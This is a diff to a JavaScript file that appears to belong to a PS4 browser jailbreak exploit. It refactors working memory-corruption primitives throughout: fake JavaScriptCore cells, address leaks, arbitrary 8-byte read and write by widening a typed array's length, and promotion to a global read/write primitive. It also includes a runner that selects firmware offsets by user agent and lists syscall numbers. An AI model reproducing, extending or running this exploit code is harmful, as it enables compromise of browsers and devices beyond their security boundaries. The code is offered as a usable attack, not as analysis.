@@ -1,39 +1,31 @@
-import { establishPrimitive } from "./core.js";
+import { establishPrimitive, releaseFakeCell, fakeCellReleased, carrierHeaderCopy, carrierHomeVector } from "./core-launch.js";
 import { offsetsFor, PS4 } from "./ps4_offsets.js";
 
-//#region int64
+/* ---------------- int64 ---------------- */
+
 function zeroFill(number, width) {
   width -= number.toString().length;
-
   if (width > 0) {
     return new Array(width + (/\./.test(number) ? 2 : 1)).join("0") + number;
   }
-
   return number + "";
 }
 
-function int64(low, hi) {
+export function int64(low, hi) {
   this.low = low >>> 0;
-
   this.hi = hi >>> 0;
-
   this.backing = null;
 
   this.add32inplace = function (val) {
     let new_lo = (((this.low >>> 0) + val) & 0xffffffff) >>> 0;
     let new_hi = this.hi >>> 0;
-
-    if (new_lo < this.low) {
-      new_hi++;
-    }
-
+    if (new_lo < this.low) new_hi++;
     this.hi = new_hi;
     this.low = new_lo;
     if (this.backing !== null) {
       if (this.backing.byteLength < val) {
         throw new Error("int64.add32inplace: overflow");
       }
-
       this.backing = new Uint8Array(
         this.backing.buffer,
         val,
@@ -45,73 +37,53 @@ function int64(low, hi) {
   this.add32 = function (val) {
     let new_lo = (((this.low >>> 0) + val) & 0xffffffff) >>> 0;
     let new_hi = this.hi >>> 0;
-
-    if (new_lo < this.low) {
-      new_hi++;
-    }
-
+    if (new_lo < this.low) new_hi++;
     let ret = new int64(new_lo, new_hi);
     if (this.backing !== null) {
       if (this.backing.byteLength < val) {
         throw new Error("int64.add32: overflow");
       }
-
       ret.backing = new Uint8Array(
         this.backing.buffer,
         val,
         this.backing.byteLength - val,
       );
     }
-
     return ret;
   };
 
   this.sub32 = function (val) {
     let new_lo = (((this.low >>> 0) - val) & 0xffffffff) >>> 0;
     let new_hi = this.hi >>> 0;
-
-    if ((new_lo > this.low) & 0xffffffff) {
-      new_hi--;
-    }
-
+    if ((new_lo > this.low) & 0xffffffff) new_hi--;
     return new int64(new_lo, new_hi);
   };
 
   this.sub32inplace = function (val) {
     let new_lo = (((this.low >>> 0) - val) & 0xffffffff) >>> 0;
     let new_hi = this.hi >>> 0;
-
-    if ((new_lo > this.low) & 0xffffffff) {
-      new_hi--;
-    }
-
+    if ((new_lo > this.low) & 0xffffffff) new_hi--;
     this.hi = new_hi;
     this.low = new_lo;
   };
 
   this.and32 = function (val) {
-    let new_lo = this.low & val;
-    let new_hi = this.hi;
-    return new int64(new_lo, new_hi);
+    return new int64(this.low & val, this.hi);
   };
 
   this.and64 = function (vallo, valhi) {
-    let new_lo = this.low & vallo;
-    let new_hi = this.hi & valhi;
-    return new int64(new_lo, new_hi);
+    return new int64(this.low & vallo, this.hi & valhi);
   };
 
   this.toString = function (radix = 16) {
     let lo_str = (this.low >>> 0).toString(radix);
     let hi_str = (this.hi >>> 0).toString(radix);
-
     if (this.hi == 0) {
       return lo_str;
     } else {
       const width = radix === 16 ? 8 : Math.ceil(32 / Math.log2(radix));
       lo_str = zeroFill(lo_str, width);
     }
-
     return hi_str + lo_str;
   };
 
@@ -119,9 +91,9 @@ function int64(low, hi) {
 }
 
 globalThis.int64 = int64;
-//#endregion
 
-//#region mem
+/* ---------------- mem ---------------- */
+
 let carrier = null;
 
 function toI64(x) {
@@ -129,7 +101,6 @@ function toI64(x) {
   if (typeof x === "number") {
     if (!Number.isFinite(x) || Math.floor(x) !== x || x < 0)
       throw new TypeError(`mem: bad numeric address ${x}`);
-
     const hi = Math.floor(x / 0x100000000);
     return new int64(x - hi * 0x100000000, hi);
   }
@@ -337,15 +308,10 @@ const PAIR_IDENT_OFFSET = 0x20;
 const MAIN_IDENT_OFFSET = 0x40;
 const PAIR_HEADER_BYTES = 0x20;
 const HOME_BYTE = 0x3c;
-
 const WORKER_LENGTH_MAX = 0xffffffff;
 
-const mainMagic = new Uint8Array([
-  0x63, 0x9e, 0x1f, 0x29, 0xd2, 0x84, 0x0b, 0x5c,
-]);
-const workerMagic = new Uint8Array([
-  0x9e, 0x37, 0x79, 0xb9, 0x7f, 0x4a, 0x7c, 0x15,
-]);
+const mainMagic = new Uint8Array([0x63, 0x9e, 0x1f, 0x29, 0xd2, 0x84, 0x0b, 0x5c]);
+const workerMagic = new Uint8Array([0x9e, 0x37, 0x79, 0xb9, 0x7f, 0x4a, 0x7c, 0x15]);
 
 const workerHeader = new Uint8Array(PAIR_HEADER_BYTES);
 const identityBytes = new Uint8Array(8);
@@ -362,10 +328,9 @@ let workerMirror = null;
 let pairVectorOffset = -1;
 const retained = [];
 
-const pairStatus = {
+export const pairStatus = {
   state: "not-attempted",
   promoted: false,
-
   committed: false,
   rolledBack: false,
   rollbackClean: null,
@@ -373,32 +338,26 @@ const pairStatus = {
   stage: "not-attempted",
   failedAt: null,
   error: null,
-
   vectorOffset: -1,
   lengthOffset: -1,
   modeOffset: -1,
   butterflyOffset: -1,
-
   mainAddress: null,
   mainVector: null,
-
   mainRecordVector: null,
   mainWindow: -1,
   mainCellFromFakeSlot: null,
   mainIdentity: null,
   mainAtHome: null,
-
   workerAddress: null,
   workerVector: null,
   workerButterfly: null,
   workerWindow: -1,
   workerLength: -1,
   workerIdentity: null,
-
   structureID: -1,
   mode: -1,
   leakvalAgrees: false,
-
   fakeAddress: null,
   fakeButterfly: null,
   released: [],
@@ -474,9 +433,7 @@ function buildPairCarrier(fake) {
     get view() {
       return workerView;
     },
-
     windowBytes: WORKER_BUFFER_SIZE,
-
     holder: fake.holder,
     holderAddress: fake.holderAddress,
     leakSlotOffset: fake.leakSlotOffset,
@@ -487,14 +444,12 @@ function buildPairCarrier(fake) {
     anchorObjectAddress: fake.anchorObjectAddress,
     textarea: fake.textarea,
     textareaAddress: fake.textareaAddress,
-
     profile: fake.profile,
     attempts: fake.attempts,
     validate,
     hostAddress: fake.hostAddress,
     fakeAddress: fake.fakeAddress,
     pair: pairStatus,
-
     assertHome() {
       if (workerView === null || workerMirror === null) return false;
       return workerView[0] === HOME_BYTE && workerMirror[0] === HOME_BYTE;
@@ -514,15 +469,9 @@ function brokenCarrier(why) {
     restore: die,
     setLeakSlot: die,
     clearLeakSlot: die,
-    get view() {
-      return die();
-    },
-    get windowBytes() {
-      return die();
-    },
-    get leakSlotAddress() {
-      return die();
-    },
+    get view() { return die(); },
+    get windowBytes() { return die(); },
+    get leakSlotAddress() { return die(); },
     validate: () => false,
     assertHome: () => false,
     profile: null,
@@ -569,7 +518,7 @@ function promoteToRealPair(onEvent) {
   if (pairStatus.promoted) throw new Error("mem.promote: already promoted");
   if (carrier === null || typeof carrier.aim !== "function")
     throw new TypeError("mem.promote: no carrier");
-  if (typeof globalThis.fakeCellReleased === "function" && globalThis.fakeCellReleased())
+  if (fakeCellReleased())
     throw new Error("mem.promote: core.js already released the fake cell");
 
   const fake = carrier;
@@ -613,34 +562,16 @@ function promoteToRealPair(onEvent) {
         `-length=+${LENGTH_OFF}-mode=+${MODE_OFF}`,
     );
 
-    const mainRecord =
-      typeof globalThis.carrierHeaderCopy === "function"
-        ? globalThis.carrierHeaderCopy()
-        : null;
-    const mainHomeVector =
-      typeof globalThis.carrierHomeVector === "function"
-        ? globalThis.carrierHomeVector()
-        : NaN;
-    if (
-      !(mainRecord instanceof Uint8Array) ||
-      mainRecord.length < PAIR_HEADER_BYTES
-    )
-      throw new Error(
-        "mem.promote: core.js's carrier record is the wrong shape",
-      );
+    const mainRecord = carrierHeaderCopy();
+    const mainHomeVector = carrierHomeVector();
+    if (!(mainRecord instanceof Uint8Array) || mainRecord.length < PAIR_HEADER_BYTES)
+      throw new Error("mem.promote: core.js's carrier record is the wrong shape");
 
     const recordVector = low48At(mainRecord, VECTOR_OFF);
     pairStatus.mainVector = toI64(mainHomeVector);
     pairStatus.mainRecordVector = toI64(recordVector);
     pairStatus.mainWindow = u32At(mainRecord, LENGTH_OFF);
     pairStatus.structureID = u32At(mainRecord, 0);
-    note(
-      "PAIR-MAIN-RECORD",
-      `home=0x${pairStatus.mainVector.toString()}` +
-        `-record=0x${pairStatus.mainRecordVector.toString()}` +
-        `-len=${pairStatus.mainWindow}-mode=${mainRecord[MODE_OFF]}` +
-        `-sid=0x${(pairStatus.structureID >>> 0).toString(16)}`,
-    );
 
     if (recordVector !== mainHomeVector)
       throw new Error(
@@ -650,44 +581,28 @@ function promoteToRealPair(onEvent) {
       );
     if (!fake.validate(mainHomeVector) || mainHomeVector % 8 !== 0)
       throw new Error(
-        "mem.promote: the recorded home vector is implausible " +
-          `(0x${pairStatus.mainVector.toString()})`,
+        `mem.promote: the recorded home vector is implausible (0x${pairStatus.mainVector.toString()})`,
       );
-
     if (pairStatus.mainWindow !== fake.windowBytes)
       throw new Error(
         `mem.promote: the record's m_length (${pairStatus.mainWindow})` +
-          ` is not the carrier window (${fake.windowBytes})` +
-          " -- LENGTH_OFF does not hold on main",
+          ` is not the carrier window (${fake.windowBytes})`,
       );
 
     mainView = fake.view;
     retained.push(mainView);
-    if (
-      !(mainView instanceof Uint8Array) ||
-      mainView.length !== fake.windowBytes ||
-      MAIN_IDENT_OFFSET + 8 > fake.windowBytes
-    )
-      throw new Error(
-        "mem.promote: the carrier's view is not what core.js described",
-      );
+    if (!(mainView instanceof Uint8Array) || mainView.length !== fake.windowBytes || MAIN_IDENT_OFFSET + 8 > fake.windowBytes)
+      throw new Error("mem.promote: the carrier's view is not what core.js described");
 
     pairStatus.fakeAddress = toI64(fake.fakeAddress);
     pairStatus.fakeButterfly = read8(fake.fakeAddress + BUTTERFLY_OFF);
-    note(
-      "PAIR-FAKE-BUTTERFLY",
-      `host=0x${toI64(fake.hostAddress).toString()}` +
-        `-fake=0x${pairStatus.fakeAddress.toString()}` +
-        `-butterfly=0x${pairStatus.fakeButterfly.toString()}`,
-    );
 
     workerBuffer = new ArrayBuffer(WORKER_BUFFER_SIZE);
     workerView = new Uint8Array(workerBuffer);
     workerMirror = new Uint8Array(workerBuffer);
     retained.push(workerBuffer, workerView, workerMirror);
     workerMirror[0] = HOME_BYTE;
-    for (let i = 0; i < 8; ++i)
-      workerMirror[PAIR_IDENT_OFFSET + i] = workerMagic[i];
+    for (let i = 0; i < 8; ++i) workerMirror[PAIR_IDENT_OFFSET + i] = workerMagic[i];
 
     if (workerView[0] !== HOME_BYTE)
       throw new Error("mem.promote: workerView does not alias workerMirror");
@@ -695,44 +610,22 @@ function promoteToRealPair(onEvent) {
     for (let i = 0; i < 8; ++i) mainView[MAIN_IDENT_OFFSET + i] = mainMagic[i];
     for (let i = 0; i < 8; ++i) {
       if (mainView[MAIN_IDENT_OFFSET + i] !== mainMagic[i])
-        throw new Error(
-          "mem.promote: main's magic did not read back through " +
-            "its own JS view -- the carrier is not at home",
-        );
+        throw new Error("mem.promote: main's magic did not read back through its own JS view");
     }
 
     const mainAddr = addrNumber(leakval(mainView));
     const workerAddr = addrNumber(leakval(workerView));
     pairStatus.mainAddress = toI64(mainAddr);
     pairStatus.workerAddress = toI64(workerAddr);
-    note(
-      "PAIR-CELLS",
-      `main=0x${pairStatus.mainAddress.toString()}` +
-        `-worker=0x${pairStatus.workerAddress.toString()}`,
-    );
     if (mainAddr === workerAddr)
       throw new Error("mem.promote: main and worker leaked the same cell");
-
     if (mainAddr % 0x10 !== 0 || workerAddr % 0x10 !== 0)
       throw new Error("mem.promote: a leaked cell is not atom-aligned");
 
     const fromFakeSlot = read8(fake.fakeAddress + VECTOR_OFF);
     pairStatus.mainCellFromFakeSlot = fromFakeSlot;
-    note(
-      "PAIR-MAIN-CELL",
-      `fake-m_vector=0x${fromFakeSlot.toString()}` +
-        `-leakval=0x${pairStatus.mainAddress.toString()}` +
-        `-at=0x${toI64(fake.fakeAddress + VECTOR_OFF).toString()}`,
-    );
-    if (
-      fromFakeSlot.low !== pairStatus.mainAddress.low ||
-      fromFakeSlot.hi !== pairStatus.mainAddress.hi
-    )
-      throw new Error(
-        "mem.promote: main CELL identity failed -- the fake " +
-          `cell's m_vector slot holds 0x${fromFakeSlot.toString()} but ` +
-          `leakval(mainView) says 0x${pairStatus.mainAddress.toString()}`,
-      );
+    if (fromFakeSlot.low !== pairStatus.mainAddress.low || fromFakeSlot.hi !== pairStatus.mainAddress.hi)
+      throw new Error("mem.promote: main CELL identity failed");
 
     proveMagic(
       note,
@@ -740,9 +633,7 @@ function promoteToRealPair(onEvent) {
       "mainIdentity",
       mainHomeVector + MAIN_IDENT_OFFSET,
       mainMagic,
-      `home=0x${pairStatus.mainVector.toString()}` +
-        `-cell=0x${pairStatus.mainAddress.toString()}` +
-        `-offset=+0x${MAIN_IDENT_OFFSET.toString(16)}`,
+      `home=0x${pairStatus.mainVector.toString()}-cell=0x${pairStatus.mainAddress.toString()}`,
     );
 
     readInto(workerHeader, workerAddr, PAIR_HEADER_BYTES);
@@ -752,13 +643,6 @@ function promoteToRealPair(onEvent) {
     pairStatus.workerWindow = u32At(workerHeader, LENGTH_OFF);
     pairStatus.workerVector = toI64(workerVector);
     pairStatus.workerButterfly = toI64(workerButterfly);
-    note(
-      "PAIR-WORKER-HEADER",
-      `sid=0x${u32At(workerHeader, 0).toString(16)}` +
-        `-vector=0x${pairStatus.workerVector.toString()}` +
-        `-len=${pairStatus.workerWindow}-mode=${pairStatus.mode}` +
-        `-butterfly=0x${pairStatus.workerButterfly.toString()}`,
-    );
 
     const gate =
       u32At(workerHeader, 0) === pairStatus.structureID &&
@@ -776,17 +660,7 @@ function promoteToRealPair(onEvent) {
       workerVector % 8 === 0 &&
       workerVector !== mainHomeVector;
     if (!gate)
-      throw new Error(
-        "mem.promote: header gate failed" +
-          ` worker-len=${pairStatus.workerWindow}` +
-          ` worker-mode=${workerHeader[MODE_OFF]}` +
-          ` main-mode=${mainRecord[MODE_OFF]}` +
-          ` worker-sid=${u32At(workerHeader, 0)}` +
-          ` main-sid=${pairStatus.structureID}` +
-          ` worker-vector=0x${pairStatus.workerVector.toString()}` +
-          ` worker-butterfly=0x${pairStatus.workerButterfly.toString()}` +
-          ` main-home=0x${pairStatus.mainVector.toString()}`,
-      );
+      throw new Error("mem.promote: header gate failed");
 
     proveMagic(
       note,
@@ -794,23 +668,12 @@ function promoteToRealPair(onEvent) {
       "workerIdentity",
       workerVector + PAIR_IDENT_OFFSET,
       workerMagic,
-      `vector=0x${pairStatus.workerVector.toString()}` +
-        `-cell=0x${pairStatus.workerAddress.toString()}` +
-        `-offset=+0x${PAIR_IDENT_OFFSET.toString(16)}`,
+      `vector=0x${pairStatus.workerVector.toString()}-cell=0x${pairStatus.workerAddress.toString()}`,
     );
-    note("PAIR-IDENTITY", "main-cell=proved-main-buffer=proved-worker=proved");
 
-    for (let i = 0; i < 8; ++i)
-      workerOriginalVector[i] = workerHeader[VECTOR_OFF + i];
-    for (let i = 0; i < 4; ++i)
-      workerOriginalLength[i] = workerHeader[LENGTH_OFF + i];
+    for (let i = 0; i < 8; ++i) workerOriginalVector[i] = workerHeader[VECTOR_OFF + i];
+    for (let i = 0; i < 4; ++i) workerOriginalLength[i] = workerHeader[LENGTH_OFF + i];
 
-    note(
-      "PAIR-COMMIT",
-      `main=0x${pairStatus.mainAddress.toString()}` +
-        `-worker=0x${pairStatus.workerAddress.toString()}` +
-        "-next=aim-without-restore",
-    );
     aimFor(workerAddr, PAIR_HEADER_BYTES);
     committed = true;
     pairStatus.committed = true;
@@ -819,37 +682,11 @@ function promoteToRealPair(onEvent) {
     pairStatus.workerLength = workerView.length;
 
     if (pairStatus.workerLength !== WORKER_LENGTH_MAX)
-      throw new Error(
-        "mem.promote: the m_length write did not land -- " +
-          `worker.length reads ${pairStatus.workerLength}`,
-      );
+      throw new Error(`mem.promote: the m_length write did not land -- worker.length reads ${pairStatus.workerLength}`);
     if (workerMirror.length !== WORKER_BUFFER_SIZE)
-      throw new Error(
-        "mem.promote: the mirror was widened too -- the write " +
-          "went somewhere structural, not to worker's m_length",
-      );
+      throw new Error("mem.promote: the mirror was widened too");
     if (workerView[0] !== HOME_BYTE)
       throw new Error("mem.promote: worker no longer sees its own buffer");
-
-    if (
-      mainView[MODE_OFF] !== workerHeader[MODE_OFF] ||
-      mainView[MODE_OFF + 1] !== 0 ||
-      mainView[MODE_OFF + 2] !== 0 ||
-      mainView[MODE_OFF + 3] !== 0
-    )
-      throw new Error("mem.promote: m_mode was disturbed by the widening");
-
-    for (let i = 0; i < 8; ++i) {
-      if (mainView[VECTOR_OFF + i] !== workerOriginalVector[i])
-        throw new Error(
-          "mem.promote: worker's m_vector moved during the widening",
-        );
-    }
-    note(
-      "PAIR-WIDENED",
-      `length=0x${WORKER_LENGTH_MAX.toString(16)}` +
-        `-mode=0x${pairStatus.mode.toString(16)}`,
-    );
 
     pairVectorOffset = VECTOR_OFF;
     carrier = buildPairCarrier(fake);
@@ -857,74 +694,23 @@ function promoteToRealPair(onEvent) {
 
     readInto(identityBytes, workerVector + PAIR_IDENT_OFFSET, 8);
     if (!sameBytes(identityBytes, workerMagic, 8))
-      throw new Error(
-        "mem.promote: read through the pair returned " +
-          `${hexOf(identityBytes, 8)}, expected ${hexOf(workerMagic, 8)}`,
-      );
-    write8(workerVector + PAIR_IDENT_OFFSET, new int64(0x0d0c0b0a, 0x04030201));
-    const back = [0x0a, 0x0b, 0x0c, 0x0d, 0x01, 0x02, 0x03, 0x04];
-    for (let i = 0; i < 8; ++i) {
-      if (workerMirror[PAIR_IDENT_OFFSET + i] !== back[i])
-        throw new Error(
-          `mem.promote: write through the pair failed at byte ${i}`,
-        );
-    }
-    for (let i = 0; i < 8; ++i)
-      workerMirror[PAIR_IDENT_OFFSET + i] = workerMagic[i];
+      throw new Error("mem.promote: read through the pair returned unexpected bytes");
 
     const workerAgain = addrNumber(leakval(workerView));
     pairStatus.leakvalAgrees = workerAgain === workerAddr;
     if (!pairStatus.leakvalAgrees)
-      throw new Error(
-        "mem.promote: leakval through the pair disagrees " +
-          `(0x${toI64(workerAgain).toString()} vs ` +
-          `0x${pairStatus.workerAddress.toString()})`,
-      );
+      throw new Error("mem.promote: leakval through the pair disagrees");
 
-    const mv = read8(mainAddr + VECTOR_OFF);
-    if (
-      mv.low !== pairStatus.workerAddress.low ||
-      mv.hi !== pairStatus.workerAddress.hi
-    )
-      throw new Error(
-        `mem.promote: main.m_vector reads 0x${mv.toString()},` +
-          ` expected worker's cell 0x${pairStatus.workerAddress.toString()}`,
-      );
-    if (read4(mainAddr + LENGTH_OFF) !== fake.windowBytes)
-      throw new Error("mem.promote: main's own m_length was disturbed");
-    note(
-      "PAIR-REPROVED",
-      `main-m_vector=0x${mv.toString()}` +
-        `-leakval=0x${toI64(workerAgain).toString()}`,
-    );
-
-    note("PAIR-RELEASE", "next=release-fake-cell-and-debris");
-    const rel =
-      typeof globalThis.releaseFakeCell === "function"
-        ? globalThis.releaseFakeCell()
-        : { released: [], historyCleared: false };
+    const rel = releaseFakeCell();
     pairStatus.released = rel.released;
     pairStatus.historyCleared = !!rel.historyCleared;
-    if (typeof globalThis.fakeCellReleased === "function" && !globalThis.fakeCellReleased())
+    if (!fakeCellReleased())
       throw new Error("mem.promote: core.js did not release the fake cell");
-    if (fake.assertHome() !== false)
-      throw new Error(
-        "mem.promote: core.js's carrier still reports itself live",
-      );
 
     pairStatus.promoted = true;
     pairStatus.state = "pair";
     pairStatus.error = null;
-    note(
-      "PAIR-UP",
-      `main=0x${pairStatus.mainAddress.toString()}` +
-        `-worker=0x${pairStatus.workerAddress.toString()}` +
-        `-home=0x${pairStatus.mainVector.toString()}` +
-        `-mode=0x${pairStatus.mode.toString(16)}` +
-        `-sid=0x${pairStatus.structureID.toString(16)}` +
-        `-released=${pairStatus.released.length}` +
-        `-history-cleared=${pairStatus.historyCleared}`,
-    );
+    note("PAIR-UP", `main=0x${pairStatus.mainAddress.toString()}-worker=0x${pairStatus.workerAddress.toString()}`);
     return pairStatus;
   } catch (error) {
     pairStatus.failedAt = pairStatus.stage;
@@ -934,10 +720,8 @@ function promoteToRealPair(onEvent) {
     if (committed) {
       pairStatus.rolledBack = true;
       try {
-        for (let i = 0; i < 8; ++i)
-          mainView[VECTOR_OFF + i] = workerOriginalVector[i];
-        for (let i = 0; i < 4; ++i)
-          mainView[LENGTH_OFF + i] = workerOriginalLength[i];
+        for (let i = 0; i < 8; ++i) mainView[VECTOR_OFF + i] = workerOriginalVector[i];
+        for (let i = 0; i < 4; ++i) mainView[LENGTH_OFF + i] = workerOriginalLength[i];
       } catch {
         clean = false;
       }
@@ -946,16 +730,8 @@ function promoteToRealPair(onEvent) {
       } catch {
         clean = false;
       }
-
       try {
-        if (
-          !(
-            workerView.length === WORKER_BUFFER_SIZE &&
-            workerMirror.length === WORKER_BUFFER_SIZE &&
-            workerView[0] === HOME_BYTE &&
-            fake.assertHome() === true
-          )
-        )
+        if (!(workerView.length === WORKER_BUFFER_SIZE && workerMirror.length === WORKER_BUFFER_SIZE && workerView[0] === HOME_BYTE && fake.assertHome() === true))
           clean = false;
       } catch {
         clean = false;
@@ -972,28 +748,20 @@ function promoteToRealPair(onEvent) {
     pairStatus.promoted = false;
     pairStatus.fallback = true;
     pairStatus.state = committed && !clean ? "broken" : "fake";
-    if (pairStatus.state === "broken")
-      carrier = brokenCarrier(pairStatus.error);
+    if (pairStatus.state === "broken") carrier = brokenCarrier(pairStatus.error);
     else if (rebound) carrier = fake;
 
     pairVectorOffset = -1;
-
     workerView = null;
     workerMirror = null;
     workerBuffer = null;
     mainView = null;
-    note(
-      "PAIR-FALLBACK",
-      `state=${pairStatus.state}` +
-        `-committed=${committed}-rollback-clean=${pairStatus.rollbackClean}` +
-        `-main-at-home=${pairStatus.mainAtHome}` +
-        `-at=${pairStatus.failedAt}-${pairStatus.error}`,
-    );
+    note("PAIR-FALLBACK", `state=${pairStatus.state}-at=${pairStatus.failedAt}-${pairStatus.error}`);
     throw error;
   }
 }
 
-function installWindowP(c, options) {
+export function installWindowP(c, options) {
   if (!c || typeof c.aim !== "function")
     throw new TypeError("mem: not a carrier");
   carrier = c;
@@ -1026,16 +794,15 @@ function installWindowP(c, options) {
       globalThis.p = undefined;
       throw new Error(
         "mem: the promotion failed AND its rollback did not " +
-          "verify -- window.p has been WITHDRAWN rather than published " +
-          `mis-aimed. failedAt=${pairStatus.failedAt} ${pairStatus.error}`,
+          `verify -- window.p has been WITHDRAWN. failedAt=${pairStatus.failedAt} ${pairStatus.error}`,
       );
     }
   }
   return prim;
 }
-//#endregion
 
-//#region jb
+/* ---------------- jb runner ---------------- */
+
 const outEl = document.getElementById("out");
 const stateEl = document.getElementById("state");
 const lines = [];
@@ -1043,20 +810,6 @@ const params = new URLSearchParams(location.search);
 
 let lastMark = Date.now();
 let retryShown = false;
-
-function triggerSpgmPlayOverlay(fwKey, detail) {
-  try {
-    if (typeof window !== "undefined") {
-      window.ps4Fw = fwKey || "14.04";
-      if (typeof window.showPlayPage === "function") {
-        window.showPlayPage(
-          "Firmware 14.04 incompatible",
-          detail || "Firmware 14.04 is not compatible on this setup.",
-        );
-      }
-    }
-  } catch (e) {}
-}
 
 function showNotice(text) {
   try {
@@ -1071,7 +824,7 @@ function showNotice(text) {
 function showRetry() {
   if (retryShown) return;
   retryShown = true;
-  showNotice("SPGM exploit failed - please retry (reopen browser)");
+  showNotice("apm -- exploit failed - please retry (reopen browser)");
 }
 
 const WATCHDOG_MS = 45000;
@@ -1080,6 +833,7 @@ const watchdog = setInterval(function () {
   if (terminal) return;
   if (Date.now() - lastMark > WATCHDOG_MS) {
     endWatchdog();
+    state("apm", "fail");
     showRetry();
   }
 }, 5000);
@@ -1111,21 +865,16 @@ const SENT_HOME = (function () {
     document.body.className = "fail";
     const msgEl = document.getElementById("msg");
     if (msgEl) {
-      msgEl.textContent =
-        "Restored by the browser. Nothing has been run -- " +
-        "going back to the start page.";
+      msgEl.textContent = "Restored by the browser. Nothing has been run -- going back to the start page.";
     }
   } catch (e) {}
   setTimeout(function () {
-    try {
-      location.replace("index.html");
-    } catch (e) {}
+    try { location.replace("index.html"); } catch (e) {}
   }, 1500);
   return true;
 })();
 
 const PROBE_MODE = params.get("probe") === "1";
-
 const VERBOSE = params.get("verbose") === "1";
 const PROSE = [
   / -- /,
@@ -1136,6 +885,7 @@ const PROSE = [
   /\s+so\s+[a-z]/,
   /\s+\([a-z][^)]{40,}\)/,
 ];
+
 function terse(s) {
   if (VERBOSE || s == null) return s;
   s = String(s);
@@ -1149,170 +899,96 @@ function terse(s) {
 }
 
 const SHOW_LOG = params.get("log") === "1";
-
-const ramBox =
-  document.getElementById("ramBox");
+const ramBox = document.getElementById("ramBox");
 
 function formatMB(bytes) {
   bytes = Number(bytes || 0);
-
-  if (bytes <= 0) {
-    return "0MB";
-  }
-
-  return (
-    (bytes / (1024 * 1024)).toFixed(2) +
-    "MB"
-  );
+  if (bytes <= 0) return "0MB";
+  return (bytes / (1024 * 1024)).toFixed(2) + "MB";
 }
 
 function updateRamBox() {
-  if (!ramBox) {
-    return;
-  }
-
-  let heapText =
-    "JS heap: N/A";
-
+  if (!ramBox) return;
+  let heapText = "JS heap: N/A";
   try {
-    if (
-      performance &&
-      performance.memory
-    ) {
-      const used =
-        Number(
-          performance.memory.usedJSHeapSize || 0,
-        );
-
-      const limit =
-        Number(
-          performance.memory.jsHeapSizeLimit || 0,
-        );
-
+    if (performance && performance.memory) {
+      const used = Number(performance.memory.usedJSHeapSize || 0);
+      const limit = Number(performance.memory.jsHeapSizeLimit || 0);
       if (limit > 0) {
-        const percent =
-          used / limit * 100;
-
-        heapText =
-          "JS heap: " +
-          percent.toFixed(1) +
-          "% (" +
-          formatMB(used) +
-          "/" +
-          formatMB(limit) +
-          ")";
+        heapText = "JS heap: " + ((used / limit) * 100).toFixed(1) + "% (" + formatMB(used) + "/" + formatMB(limit) + ")";
       } else {
-        heapText =
-          "JS heap: " +
-          formatMB(used);
+        heapText = "JS heap: " + formatMB(used);
       }
     }
-  } catch (ramError) {
-    heapText =
-      "JS heap: error";
+  } catch (e) {
+    heapText = "JS heap: error";
   }
 
-  let coreText =
-    "core: N/A";
-
+  let coreText = "core: N/A";
   try {
-    const info =
-      globalThis.__CORE_MEM_INFO;
-
+    const info = globalThis.__CORE_MEM_INFO;
     if (info) {
       coreText =
-        "core: slots=" +
-        info.slots +
-        " drain=" +
-        info.drainCount +
-        "x" +
-        formatMB(info.drainSize) +
-        " est=" +
-        formatMB(info.estimatedBytes) +
-        " mem=" +
-        info.memLevel;
+        "core: slots=" + info.slots +
+        " drain=" + info.drainCount + "x" + formatMB(info.drainSize) +
+        " est=" + formatMB(info.estimatedBytes) +
+        " mem=" + info.memLevel;
     }
-  } catch (coreError) {
-    coreText =
-      "core: error";
+  } catch (e) {
+    coreText = "core: error";
   }
 
-  ramBox.textContent =
-    heapText + " | " + coreText;
+  ramBox.textContent = heapText + " | " + coreText;
 }
 
 if (ramBox) {
   updateRamBox();
-
-  setInterval(
-    updateRamBox,
-    500,
-  );
+  setInterval(updateRamBox, 500);
 }
 
 if (SHOW_LOG && !SENT_HOME && document.body) document.body.className = "log";
 
-function finishUI(ok, ran, fwKey) {
+function finishUI(ok, ran) {
   endWatchdog();
+  if (stateEl) {
+    stateEl.textContent = ok ? "DONE" : "apm";
+    stateEl.className = ok ? "ok" : "fail";
+  }
   if (SHOW_LOG || !document.body) return;
   const m = document.getElementById("msg");
-  if (m)
+  if (m) {
     m.textContent = ok
-      ? "SPGM READY"
+      ? "DONE"
       : ran
-        ? "Refresh the page and run again"
-        : "Refresh the page and run again";
-  document.body.className = ok ? "done" : "fail";
-  if (!ok && String(fwKey || "") === "14.04") {
-    triggerSpgmPlayOverlay("14.04", "Firmware 14.04 incompatible or failed on this setup.");
+        ? "apm -- Restart your console"
+        : "apm -- Refresh the page and run again";
   }
+  document.body.className = ok ? "done" : "fail";
 }
 
 function mark(tag, detail) {
   lastMark = Date.now();
-  const raw = detail;
   detail = terse(detail);
-
-  lines.push(
-    tag +
-    (
-      detail == null || detail === ""
-        ? ""
-        : "  " + detail
-    ),
-  );
-
-  if (lines.length > 600) {
-    lines.splice(
-      0,
-      lines.length - 600,
-    );
-  }
-
+  lines.push(tag + (detail == null || detail === "" ? "" : "  " + detail));
+  if (lines.length > 600) lines.splice(0, lines.length - 600);
   if (SHOW_LOG && outEl) {
-    outEl.textContent =
-      lines.join("\n");
-
-    outEl.scrollTop =
-      outEl.scrollHeight;
+    outEl.textContent = lines.join("\n");
+    outEl.scrollTop = outEl.scrollHeight;
   }
-
 }
 
 function trace(tag, detail) {
   if (VERBOSE) mark(tag, detail);
 }
+
 function state(t, c) {
   if (!SHOW_LOG || !stateEl) return;
   stateEl.textContent = t;
   stateEl.className = c || "";
 }
+
 function check(name, ok, detail) {
-  if (ok) {
-    mark("PROOF-OK", name + (detail ? "  " + detail : ""));
-  } else {
-    mark("PROOF-FAIL", name + (detail ? "  " + detail : ""));
-  }
+  mark(ok ? "PROOF-OK" : "PROOF-FAIL", name + (detail ? "  " + detail : ""));
   return ok;
 }
 
@@ -1342,6 +1018,7 @@ const SYS = {
   kill: 37,
   getppid: 39,
 };
+
 const JSVALUE_UNDEFINED = new int64(0x0a, 0xfffffff7);
 const keepAlive = [];
 let mainMf = null,
@@ -1351,325 +1028,134 @@ let mainMf = null,
 (async function () {
   if (SENT_HOME) return;
   let p = null;
-  let fwKey = "unknown";
 
   try {
     const { key, off } = offsetsFor(navigator.userAgent);
-    fwKey = key || "unknown";
-    if (typeof window !== "undefined") window.ps4Fw = fwKey;
     mark("FW", key || "(not a PS4 UA)");
     if (!off) {
-      try {
-        document.body.classList.add("log");
-      } catch (e) {}
-
+      try { document.body.classList.add("log"); } catch (e) {}
       state("not a PS4 browser - debug mode", "warn");
-
-      mark(
-        "NONPS4-DEBUG",
-        "ua=" + (navigator.userAgent || "unknown"),
-      );
-
-      try {
